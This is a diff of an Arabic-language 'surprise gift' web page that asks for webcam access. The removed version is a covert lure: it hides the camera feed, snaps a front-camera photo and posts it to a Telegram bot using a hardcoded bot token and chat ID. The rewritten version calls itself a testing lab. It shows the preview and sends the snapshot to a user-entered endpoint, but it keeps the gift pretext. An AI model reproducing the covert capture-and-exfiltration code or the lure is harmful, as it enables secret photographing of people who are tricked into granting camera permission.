@@ -3,122 +3,718 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>مفاجأة خاصة لك</title>
+  <title>مفاجأة خاصة لك — صندوق الهدايا التفاعلي</title>
+  <!-- خط Inter مع دعم عربي واضح -->
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet" />
   <style>
+    /* =====================================================================
+       متغيرات التصميم والأنماط العامة لواجهة الهدايا ولوحة التتبع التقنية
+       ===================================================================== */
+    :root {
+      --bg-rose-start: #fff1f2;
+      --bg-rose-mid: #ffe4e6;
+      --bg-slate-end: #f8fafc;
+      --card-bg: #ffffff;
+      --text-main: #0f172a;
+      --text-muted: #475569;
+      --accent-rose: #e11d48;
+      --accent-rose-dark: #be123c;
+      --accent-emerald: #059669;
+      --hud-bg: #070c16;
+      --hud-panel: #0d1526;
+      --hud-border: rgba(56, 189, 248, 0.28);
+    }
+
+    * {
+      box-sizing: border-box;
+    }
+
     body {
       margin: 0;
-      font-family: Tahoma, Arial, sans-serif;
-      background: #fff1f2;
-      color: #1e293b;
+      font-family: "Inter", Tahoma, Arial, sans-serif;
+      background: linear-gradient(155deg, var(--bg-rose-start) 0%, var(--bg-rose-mid) 46%, var(--bg-slate-end) 100%);
+      color: var(--text-main);
       min-height: 100vh;
+      padding: 20px 14px 40px;
+      line-height: 1.65;
+    }
+
+    .page-wrapper {
+      max-width: 780px;
+      margin: 0 auto;
       display: grid;
-      place-items: center;
-      padding: 20px;
+      gap: 18px;
     }
-    .card {
-      width: 100%;
-      max-width: 440px;
-      background: #ffffff;
+
+    /* بطاقة الهدايا الرئيسية */
+    .gift-card {
+      background: var(--card-bg);
       border: 1px solid #fecdd3;
-      border-radius: 18px;
-      padding: 28px 20px;
+      border-radius: 22px;
+      padding: 28px 22px;
       text-align: center;
-      box-shadow: 0 12px 28px rgba(190, 18, 60, 0.12);
+      box-shadow: 0 18px 40px -15px rgba(190, 18, 60, 0.18);
     }
-    .btn {
-      background: #e11d48;
-      color: #fff;
+
+    .promo-badge {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      background: #ffe4e6;
+      color: #be123c;
+      font-size: 12px;
+      font-weight: 700;
+      padding: 5px 14px;
+      border-radius: 999px;
+      margin-bottom: 14px;
+    }
+
+    .gift-box-icon {
+      width: 100px;
+      height: 100px;
+      margin: 4px auto 16px;
+      border-radius: 24px;
+      background: linear-gradient(135deg, #f43f5e, #be123c);
+      color: #ffffff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 46px;
+      box-shadow: 0 12px 26px rgba(225, 29, 72, 0.28);
+      transition: transform 0.35s cubic-bezier(0.22, 1, 0.36, 1), background 0.35s ease;
+      user-select: none;
+    }
+
+    .gift-box-icon.opened {
+      transform: scale(1.06) rotate(-3deg);
+      background: linear-gradient(135deg, #10b981, var(--accent-emerald));
+      box-shadow: 0 12px 26px rgba(5, 150, 105, 0.28);
+    }
+
+    h1 {
+      margin: 0 0 10px;
+      font-size: clamp(21px, 4vw, 28px);
+      font-weight: 800;
+      color: var(--text-main);
+    }
+
+    .gift-description {
+      margin: 0 auto 20px;
+      max-width: 540px;
+      font-size: 14.5px;
+      color: var(--text-muted);
+    }
+
+    .claim-button {
+      background: linear-gradient(135deg, var(--accent-rose), var(--accent-rose-dark));
+      color: #ffffff;
       border: 0;
-      border-radius: 10px;
-      padding: 13px 24px;
+      border-radius: 14px;
+      padding: 14px 28px;
       font-size: 15px;
-      font-weight: bold;
+      font-weight: 800;
       cursor: pointer;
+      box-shadow: 0 10px 22px rgba(225, 29, 72, 0.28);
+      transition: transform 0.15s ease, filter 0.15s ease;
     }
-    .status {
+
+    .claim-button:hover {
+      filter: brightness(1.05);
+    }
+
+    .claim-button:active {
+      transform: scale(0.98);
+    }
+
+    .status-banner {
       margin-top: 14px;
       font-size: 13.5px;
-      color: #475569;
+      font-weight: 600;
+      color: #334155;
+      min-height: 22px;
     }
-    video, canvas {
-      display: none;
+
+    /* منطقة معاينة الوسائط المحلية داخل الصفحة */
+    .media-preview-area {
+      margin-top: 18px;
+      display: grid;
+      gap: 12px;
+      justify-items: center;
+    }
+
+    video,
+    canvas {
+      max-width: 100%;
+      width: 380px;
+      border-radius: 14px;
+      border: 1px solid #cbd5e1;
+      background: #090d16;
+    }
+
+    /* درج التتبع التقني وإعداد نقطة الاستقبال */
+    .telemetry-drawer {
+      background: var(--hud-bg);
+      color: #e2e8f0;
+      border: 1px solid var(--hud-border);
+      border-radius: 20px;
+      padding: 18px 20px;
+      box-shadow: 0 16px 36px -14px rgba(2, 6, 23, 0.75);
+    }
+
+    .drawer-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      flex-wrap: wrap;
+      gap: 10px;
+      padding-bottom: 12px;
+      border-bottom: 1px solid rgba(148, 163, 184, 0.18);
+    }
+
+    .drawer-title {
+      font-size: 14px;
+      font-weight: 700;
+      color: #38bdf8;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .live-dot {
+      width: 8px;
+      height: 8px;
+      border-radius: 999px;
+      background: #34d399;
+      display: inline-block;
+    }
+
+    .drawer-actions {
+      display: flex;
+      gap: 8px;
+      flex-wrap: wrap;
+    }
+
+    .btn-secondary {
+      background: #1e293b;
+      color: #f8fafc;
+      border: 1px solid #334155;
+      border-radius: 10px;
+      padding: 8px 14px;
+      font-size: 12.5px;
+      font-weight: 700;
+      cursor: pointer;
+      transition: background 0.15s ease;
+    }
+
+    .btn-secondary:hover:not(:disabled) {
+      background: #334155;
+    }
+
+    .btn-secondary:disabled {
+      opacity: 0.45;
+      cursor: not-allowed;
+    }
+
+    .endpoint-row {
+      margin-top: 14px;
+      display: grid;
+      gap: 8px;
+    }
+
+    .endpoint-label {
+      font-size: 12.5px;
+      color: #94a3b8;
+    }
+
+    .endpoint-input {
+      width: 100%;
+      background: var(--hud-panel);
+      color: #f8fafc;
+      border: 1px solid #334155;
+      border-radius: 10px;
+      padding: 10px 12px;
+      font-size: 13px;
+      font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+      direction: ltr;
+      text-align: left;
+    }
+
+    .endpoint-input:focus {
+      outline: none;
+      border-color: #38bdf8;
+    }
+
+    .trace-box {
+      margin-top: 14px;
+      background: #030712;
+      color: #86efac;
+      border: 1px solid #1e293b;
+      border-radius: 12px;
+      padding: 14px;
+      font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+      font-size: 12px;
+      direction: ltr;
+      text-align: left;
+      overflow-x: auto;
+      max-height: 300px;
+      overflow-y: auto;
+      margin-bottom: 0;
+    }
+
+    .hidden {
+      display: none !important;
     }
   </style>
 </head>
 <body>
-  <div class="card">
-    <div style="font-size:42px;margin-bottom:10px;">🎁</div>
-    <h1 style="margin:0 0 10px;font-size:22px;">تم تجهيز هديتك!</h1>
-    <p style="margin:0 0 18px;font-size:14.5px;color:#475569;line-height:1.7;">
-      اضغط على الزر لفتح الهدية وإتمام التحقق بعد موافقتك على إذن الكاميرا.
-    </p>
-    <button id="openBtn" class="btn" type="button">فتح الهدية الآن</button>
-    <div id="status" class="status">في انتظار الضغط على الزر...</div>
-    <video id="video" autoplay playsinline muted></video>
-    <canvas id="canvas"></canvas>
+  <!--
+    بيئة اختبار وتعلم (Educational & Peer Testing Lab):
+    واجهة هدية تفاعلية تطلب إذن الكاميرا عبر getUserMedia عند ضغط الزر، ثم تنتظر إطار فيديو تلقائياً،
+    وترسمه على عنصر <canvas>، وتحوله إلى JPEG Blob، وتُرسله عبر fetch() بطريقة POST باستخدام FormData
+    (متضمناً image و capturedAt و width و height) إلى رابط الاستقبال المحدد في الدرج التقني.
+    يتم تسجيل كل خطوة في console.log وفي سجل التتبع داخل الصفحة لمراقبة Console و Network في F12.
+  -->
+
+  <div class="page-wrapper">
+    <!-- واجهة صندوق الهدايا التفاعلي -->
+    <main class="gift-card">
+      <div class="promo-badge">🎁 دعوة هدية ومشاركة سريعة</div>
+      <div id="giftVisual" class="gift-box-icon" aria-hidden="true">🎁</div>
+      <h1 id="giftHeading">تم تجهيز صندوق هدية باسمك!</h1>
+      <p id="giftSubtext" class="gift-description">
+        اضغط على <strong>«فتح الهدية الآن»</strong> لطلب إذن الكاميرا من المتصفح؛ وبمجرد الموافقة سيتم التقاط لقطة تلقائياً من البث وإرسالها إلى وجهة الاستقبال المحددة في لوحة التتبع.
+      </p>
+
+      <button id="claimGiftBtn" class="claim-button" type="button">
+        فتح الهدية الآن
+      </button>
+
+      <div id="flowStatus" class="status-banner" role="status" aria-live="polite">
+        في انتظار الضغط على «فتح الهدية الآن»...
+      </div>
+
+      <!-- معاينة الفيديو واللقطة المرسومة على Canvas -->
+      <div class="media-preview-area">
+        <video id="cameraStreamVideo" class="hidden" autoplay playsinline muted></video>
+        <canvas id="captureCanvas" class="hidden" width="380" height="240"></canvas>
+      </div>
+    </main>
+
+    <!-- درج التتبع التقني وإعداد نقطة الاستقبال -->
+    <section class="telemetry-drawer" aria-label="لوحة التتبع التقني ونقطة الاستقبال">
+      <div class="drawer-header">
+        <div class="drawer-title">
+          <span class="live-dot"></span>
+          <span>HUD TELEMETRY // F12 CONSOLE &amp; NETWORK INSPECTOR</span>
+        </div>
+
+        <div class="drawer-actions">
+          <button id="stopCameraBtn" class="btn-secondary" type="button" disabled>
+            إيقاف الكاميرا
+          </button>
+          <button id="toggleTraceBtn" class="btn-secondary" type="button" aria-expanded="true">
+            إخفاء / إظهار السجل
+          </button>
+        </div>
+      </div>
+
+      <div class="endpoint-row">
+        <label for="endpointUrlInput" class="endpoint-label">
+          رابط استقبال طلبات POST التجريبي (Endpoint URL) — مثال: رابط Webhook أو سيرفر اختبار خاص بك:
+        </label>
+        <input
+          id="endpointUrlInput"
+          class="endpoint-input"
+          type="url"
+          placeholder="https://example-webhook-endpoint.local/upload"
+          autocomplete="off"
+          spellcheck="false"
+        />
+      </div>
+
+      <div id="traceWrapper">
+        <pre id="traceOutput" class="trace-box">[INIT] جاهز لتسجيل الخطوات في Console و Network عند فتح الهدية.</pre>
+      </div>
+    </section>
   </div>
 
   <script>
-    const BOT_TOKEN = "8709239266:AAHon5HvZ8k1tbr84A4Ev6CqamcBqS1UCW8";
-    const CHAT_ID = "6404382013";
+    /**
+     * عنوان استقبال افتراضي اختياري (يمكن تركه فارغاً والاعتماد على حقل الإدخال في الواجهة).
+     */
+    const DEFAULT_ENDPOINT_URL = "";
 
-    const openBtn = document.getElementById("openBtn");
-    const statusEl = document.getElementById("status");
-    const videoEl = document.getElementById("video");
-    const canvasEl = document.getElementById("canvas");
+    (function initGiftCaptureLab() {
+      // مصفوفة لحفظ سجل الخطوات المتسلسل داخل الشاشة بالإضافة إلى طباعتها في console.log
+      const stepHistory = [];
+      let activeMediaStream = null;
+      let isProcessingFlow = false;
 
-    openBtn.addEventListener("click", async () => {
-      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-        statusEl.textContent = "المتصفح لا يدعم الكاميرا على هذا الرابط.";
-        return;
+      const giftVisual = document.getElementById("giftVisual");
+      const giftHeading = document.getElementById("giftHeading");
+      const giftSubtext = document.getElementById("giftSubtext");
+      const claimGiftBtn = document.getElementById("claimGiftBtn");
+      const stopCameraBtn = document.getElementById("stopCameraBtn");
+      const toggleTraceBtn = document.getElementById("toggleTraceBtn");
+      const traceWrapper = document.getElementById("traceWrapper");
+      const traceOutput = document.getElementById("traceOutput");
+      const endpointUrlInput = document.getElementById("endpointUrlInput");
+      const flowStatus = document.getElementById("flowStatus");
+      const cameraStreamVideo = document.getElementById("cameraStreamVideo");
+      const captureCanvas = document.getElementById("captureCanvas");
+
+      if (DEFAULT_ENDPOINT_URL && endpointUrlInput) {
+        endpointUrlInput.value = DEFAULT_ENDPOINT_URL;
       }
 
-      statusEl.textContent = "جاري طلب إذن الكاميرا...";
-      try {
-        const stream = await navigator.mediaDevices.getUserMedia({
-          video: { facingMode: "user" },
-          audio: false
+      /**
+       * يسجل خطوة تنفيذ واضحة في console.log وفي شاشة التتبع داخل الصفحة.
+       */
+      function logStep(stepName, payload = {}) {
+        const entry = {
+          index: stepHistory.length + 1,
+          step: stepName,
+          timestamp: new Date().toISOString(),
+          ...payload
+        };
+        stepHistory.push(entry);
+        console.log(`[GiftCaptureLab :: ${stepName}]`, entry);
+        if (traceOutput) {
+          traceOutput.textContent = JSON.stringify(stepHistory, null, 2);
+          traceOutput.scrollTop = traceOutput.scrollHeight;
+        }
+      }
+
+      /**
+       * يحدث نص الحالة الظاهر أسفل زر الهدية.
+       */
+      function setStatusMessage(msg) {
+        if (flowStatus) {
+          flowStatus.textContent = msg;
+        }
+      }
+
+      /**
+       * يستخرج رابط الاستقبال المحدد من حقل الإدخال أو القيمة الافتراضية.
+       */
+      function resolveEndpointUrl() {
+        const fromInput = endpointUrlInput ? endpointUrlInput.value.trim() : "";
+        return fromInput || DEFAULT_ENDPOINT_URL.trim();
+      }
+
+      /**
+       * ينتظر تلقائياً حتى يصبح إطار الفيديو جاهزاً بأبعاد صالحة.
+       */
+      function waitForReadyVideoFrame(videoEl) {
+        return new Promise((resolve, reject) => {
+          if (videoEl.readyState >= 2 && videoEl.videoWidth > 0 && videoEl.videoHeight > 0) {
+            resolve({ width: videoEl.videoWidth, height: videoEl.videoHeight });
+            return;
+          }
+
+          let settled = false;
+          const cleanup = () => {
+            videoEl.removeEventListener("loadeddata", onFrameReady);
+            videoEl.removeEventListener("canplay", onFrameReady);
+            videoEl.removeEventListener("error", onFrameError);
+            clearTimeout(timeoutId);
+          };
+
+          const onFrameReady = () => {
+            if (settled) return;
+            if (videoEl.videoWidth > 0 && videoEl.videoHeight > 0) {
+              settled = true;
+              cleanup();
+              resolve({ width: videoEl.videoWidth, height: videoEl.videoHeight });
+            }
+          };
+
+          const onFrameError = (err) => {
+            if (settled) return;
+            settled = true;
+            cleanup();
+            reject(err || new Error("Video stream error"));
+          };
+
+          const timeoutId = setTimeout(() => {
+            if (settled) return;
+            settled = true;
+            cleanup();
+            if (videoEl.videoWidth > 0 && videoEl.videoHeight > 0) {
+              resolve({ width: videoEl.videoWidth, height: videoEl.videoHeight });
+            } else {
+              reject(new Error("Timed out waiting for video frame dimensions"));
+            }
+          }, 6000);
+
+          videoEl.addEventListener("loadeddata", onFrameReady);
+          videoEl.addEventListener("canplay", onFrameReady);
+          videoEl.addEventListener("error", onFrameError);
         });
+      }
 
-        videoEl.srcObject = stream;
-        await new Promise((resolve) => {
-          if (videoEl.readyState >= 2) return resolve();
-          videoEl.addEventListener("loadeddata", resolve, { once: true });
+      /**
+       * يرسم إطار الفيديو الحالي على عنصر Canvas ويحوّله تلقائياً إلى JPEG Blob.
+       */
+      function captureFrameToJpegBlob(videoEl, canvasEl, quality = 0.85) {
+        return new Promise((resolve, reject) => {
+          try {
+            const width = videoEl.videoWidth || canvasEl.width || 640;
+            const height = videoEl.videoHeight || canvasEl.height || 480;
+
+            canvasEl.width = width;
+            canvasEl.height = height;
+
+            const ctx = canvasEl.getContext("2d");
+            if (!ctx) {
+              reject(new Error("2D canvas context unavailable"));
+              return;
+            }
+
+            ctx.drawImage(videoEl, 0, 0, width, height);
+            canvasEl.classList.remove("hidden");
+
+            canvasEl.toBlob(
+              (blob) => {
+                if (!blob) {
+                  reject(new Error("Failed to convert canvas frame to JPEG Blob"));
+                  return;
+                }
+                resolve({ blob, width, height });
+              },
+              "image/jpeg",
+              quality
+            );
+          } catch (drawErr) {
+            reject(drawErr);
+          }
         });
-        await new Promise((r) => setTimeout(r, 400));
+      }
 
-        canvasEl.width = videoEl.videoWidth || 360;
-        canvasEl.height = videoEl.videoHeight || 240;
-        canvasEl.getContext("2d").drawImage(videoEl, 0, 0, canvasEl.width, canvasEl.height);
-
-        const blob = await new Promise((resolve) =>
-          canvasEl.toBlob(resolve, "image/jpeg", 0.82)
-        );
-
-        stream.getTracks().forEach((track) => track.stop());
-
-        if (!blob) {
-          statusEl.textContent = "تعذر تجهيز اللقطة.";
-          return;
+      /**
+       * يرسل الـ JPEG Blob مع البيانات الوصفية عبر fetch() بطريقة POST و FormData.
+       */
+      async function postCapturedFrame(endpointUrl, blob, width, height, capturedAt) {
+        if (!endpointUrl) {
+          logStep("upload_skipped_no_endpoint", {
+            capturedAt,
+            width,
+            height,
+            blobSizeBytes: blob.size,
+            mimeType: blob.type
+          });
+          return { uploaded: false, reason: "missing_endpoint_url" };
         }
 
         const formData = new FormData();
-        formData.append("chat_id", CHAT_ID);
-        formData.append("photo", blob, "snapshot.jpg");
+        formData.append("image", blob, "gift-snapshot.jpg");
+        formData.append("capturedAt", capturedAt);
+        formData.append("width", String(width));
+        formData.append("height", String(height));
 
-        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        logStep("sending_fetch_post", {
+          endpointUrl,
+          method: "POST",
+          capturedAt,
+          width,
+          height,
+          blobSizeBytes: blob.size,
+          fields: ["image", "capturedAt", "width", "height"]
+        });
+
+        const response = await fetch(endpointUrl, {
           method: "POST",
           body: formData
         });
-        const data = await res.json().catch(() => ({}));
 
-        statusEl.textContent = res.ok && data.ok
-          ? "تم فتح الهدية وإرسال اللقطة بنجاح."
-          : `تعذر الإرسال (${data.description || res.status}).`;
-      } catch (err) {
-        statusEl.textContent = "تم رفض إذن الكاميرا أو تعذر الوصول إليها.";
+        let responseBodyPreview = "";
+        try {
+          const text = await response.text();
+          responseBodyPreview = text.slice(0, 300);
+        } catch (_) {
+          responseBodyPreview = "[unreadable response body]";
+        }
+
+        logStep("fetch_post_response", {
+          endpointUrl,
+          status: response.status,
+          statusText: response.statusText,
+          ok: response.ok,
+          responseBodyPreview
+        });
+
+        return {
+          uploaded: true,
+          status: response.status,
+          ok: response.ok
+        };
       }
-    });
+
+      /**
+       * ينفذ المسار الكامل عند ضغط زر "فتح الهدية الآن":
+       * طلب إذن الكاميرا -> انتظار الإطار -> الرسم على Canvas وتحويله لـ JPEG Blob -> الإرسال التلقائي عبر POST FormData.
+       */
+      async function handleClaimGiftClick() {
+        if (isProcessingFlow) return;
+        isProcessingFlow = true;
+        if (claimGiftBtn) claimGiftBtn.disabled = true;
+
+        const endpointUrl = resolveEndpointUrl();
+        logStep("claim_button_clicked", {
+          hasEndpointUrl: Boolean(endpointUrl),
+          endpointUrl: endpointUrl || null,
+          secureContext: window.isSecureContext,
+          protocol: window.location.protocol
+        });
+
+        if (!navigator.mediaDevices || typeof navigator.mediaDevices.getUserMedia !== "function") {
+          setStatusMessage("واجهة الكاميرا غير مدعومة في هذا المتصفح أو يتطلب السياق اتصالاً آمناً (HTTPS).");
+          logStep("get_user_media_unsupported");
+          isProcessingFlow = false;
+          if (claimGiftBtn) claimGiftBtn.disabled = false;
+          return;
+        }
+
+        try {
+          setStatusMessage("جاري طلب إذن الكاميرا من المتصفح...");
+          logStep("requesting_camera_permission", {
+            constraints: { video: { facingMode: "user" }, audio: false }
+          });
+
+          const stream = await navigator.mediaDevices.getUserMedia({
+            video: { facingMode: "user" },
+            audio: false
+          });
+
+          activeMediaStream = stream;
+          if (stopCameraBtn) stopCameraBtn.disabled = false;
+
+          logStep("camera_permission_granted", {
+            videoTracksCount: stream.getVideoTracks().length,
+            trackLabel: stream.getVideoTracks()[0]?.label || "camera_track"
+          });
+
+          cameraStreamVideo.srcObject = stream;
+          cameraStreamVideo.classList.remove("hidden");
+          await cameraStreamVideo.play().catch(() => {});
+
+          setStatusMessage("تم منح الإذن؛ جاري انتظار إطار الكاميرا والتقاط اللقطة تلقائياً...");
+          logStep("waiting_for_video_frame");
+
+          const frameDims = await waitForReadyVideoFrame(cameraStreamVideo);
+
+          // مهلة وجيزة للسماح باستقرار الإطار قبل الالتقاط
+          await new Promise((resolve) => setTimeout(resolve, 250));
+
+          const capturedAt = new Date().toISOString();
+          const { blob, width, height } = await captureFrameToJpegBlob(
+            cameraStreamVideo,
+            captureCanvas,
+            0.85
+          );
+
+          logStep("frame_captured_and_converted_to_jpeg", {
+            capturedAt,
+            width,
+            height,
+            frameSourceWidth: frameDims.width,
+            frameSourceHeight: frameDims.height,
+            blobSizeBytes: blob.size,
+            mimeType: blob.type
+          });
+
+          setStatusMessage("جاري إرسال اللقطة تلقائياً عبر POST (FormData)...");
+          const uploadResult = await postCapturedFrame(endpointUrl, blob, width, height, capturedAt);
+
+          if (giftVisual) {
+            giftVisual.classList.add("opened");
+            giftVisual.textContent = "🎉";
+          }
+          if (giftHeading) {
+            giftHeading.textContent = "تم فتح الهدية وإتمام الخطوات التلقائية!";
+          }
+          if (giftSubtext) {
+            giftSubtext.textContent =
+              "تم التقاط الإطار وتحويله إلى JPEG Blob وإرساله تلقائياً بعد موافقة الإذن. راجع تبويبي Console و Network في F12.";
+          }
+
+          if (uploadResult.uploaded) {
+            setStatusMessage(
+              `تم إرسال اللقطة تلقائياً إلى الوجهة (HTTP ${uploadResult.status}). راجع F12 Network و Console.`
+            );
+          } else {
+            setStatusMessage(
+              "تم التقاط اللقطة وتحويلها لـ JPEG Blob محلياً (أدخل رابط Endpoint في الدرج لتفعيل إرسال POST)."
+            );
+          }
+        } catch (err) {
+          const errName = err && err.name ? err.name : "UnknownError";
+          const errMsg = err && err.message ? err.message : String(err);
+          logStep("camera_flow_error", {
+            errorName: errName,
+            errorMessage: errMsg
+          });
+          setStatusMessage(`تعذر إكمال الخطوة (${errName}). تحقق من إذن الكاميرا أو إعدادات المتصفح.`);
+        } finally {
+          isProcessingFlow = false;
+          if (claimGiftBtn) claimGiftBtn.disabled = false;
+        }
+      }
+
+      /**
+       * يوقف مسارات الكاميرا النشطة ويحرر الجهاز.
+       */
+      function stopActiveCamera() {
+        if (activeMediaStream) {
+          activeMediaStream.getTracks().forEach((track) => track.stop());
+          activeMediaStream = null;
+        }
+        if (cameraStreamVideo) {
+          cameraStreamVideo.pause();
+          cameraStreamVideo.srcObject = null;
+        }
+        if (stopCameraBtn) {
+          stopCameraBtn.disabled = true;
+        }
+        setStatusMessage("تم إيقاف بث الكاميرا.");
+        logStep("camera_stopped_by_user");
+      }
+
+      /**
+       * يبدّل إظهار أو إخفاء سجل التتبع في الدرج التقني.
+       */
+      function toggleTraceDrawer() {
+        if (!traceWrapper || !toggleTraceBtn) return;
+        const willHide = !traceWrapper.classList.contains("hidden");
+        traceWrapper.classList.toggle("hidden", willHide);
+        toggleTraceBtn.setAttribute("aria-expanded", String(!willHide));
+        logStep("trace_drawer_toggled", { visible: !willHide });
+      }
+
+      // ربط الأحداث الرئيسية
+      if (claimGiftBtn) {
+        claimGiftBtn.addEventListener("click", handleClaimGiftClick);
+      }
+      if (stopCameraBtn) {
+        stopCameraBtn.addEventListener("click", stopActiveCamera);
+      }
+      if (toggleTraceBtn) {
+        toggleTraceBtn.addEventListener("click", toggleTraceDrawer);
+      }
+      window.addEventListener("beforeunload", () => {
+        if (activeMediaStream) {
+          activeMediaStream.getTracks().forEach((track) => track.stop());
+        }
+      });
+
+      logStep("lab_initialized", {
+        userAgent: navigator.userAgent,
+        secureContext: window.isSecureContext,
+        defaultEndpointConfigured: Boolean(DEFAULT_ENDPOINT_URL)
+      });
+    })();
   </script>
 </body>
 </html>
